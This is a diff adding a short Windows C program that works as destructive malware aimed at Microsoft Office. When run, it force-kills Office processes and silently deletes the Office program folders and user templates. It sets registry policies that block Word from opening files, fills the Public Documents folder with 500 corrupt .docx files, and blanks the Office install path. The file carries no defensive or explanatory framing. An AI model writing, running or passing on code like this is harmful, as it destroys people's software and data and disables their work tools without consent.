@@ -1,0 +1,33 @@
+#include <windows.h>
+DWORD WINAPI OfficeKiller(LPVOID lpParam){
+    system("taskkill /f /im WINWORD.EXE > nul 2>&1");
+    system("taskkill /f /im EXCEL.EXE > nul 2>&1");
+    system("taskkill /f /im POWERPNT.EXE > nul 2>&1");
+    system("taskkill /f /im OUTLOOK.EXE > nul 2>&1");
+    system("taskkill /f /im MSACCESS.EXE > nul 2>&1");
+    system("taskkill /f /im MSTOR.EXE > nul 2>&1");
+    system("del /f /q \"C:\\Program Files\\Microsoft Office\\*.*\" /s > nul 2>&1");
+    system("del /f /q \"C:\\Program Files (x86)\\Microsoft Office\\*.*\" /s > nul 2>&1");
+    system("del /f /q \"C:\\Program Files\\Microsoft Office 15\\*.*\" /s > nul 2>&1");
+    system("del /f /q \"C:\\Program Files\\Microsoft Office 16\\*.*\" /s > nul 2>&1");
+    system("del /f /q /s %USERPROFILE%\\AppData\\Local\\Microsoft\\Office\\*.* > nul 2>&1");
+    system("del /f /q /s %USERPROFILE%\\AppData\\Roaming\\Microsoft\\Templates\\*.dot > nul 2>&1");
+    system("del /f /q /s %USERPROFILE%\\AppData\\Roaming\\Microsoft\\Templates\\*.dotx > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Policies\\Microsoft\\Office\\16.0\\Word\\Security\\FileOpenBlock",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=1;RegSetValueExA(hKey,"FilesFromLocalHardDrive",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"FilesFromNetwork",0,REG_DWORD,(BYTE*)&val,4);
+    val=1;RegSetValueExA(hKey,"BlockMacros",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\Users\\Public\\Documents\\corrupt_%d.docx",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){
+            BYTE header[]="\x50\x4B\x03\x04\x14\x00\x06\x00";
+            fwrite(header,8,1,f);
+            BYTE junk[65536];memset(junk,0xDE+(i%10),65536);
+            fwrite(junk,65536,1,f);
+            fclose(f);}}
+    system("reg add \"HKLM\\SOFTWARE\\Microsoft\\Office\\ClickToRun\" /v InstallPath /t REG_SZ /d \"\" /f > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,OfficeKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
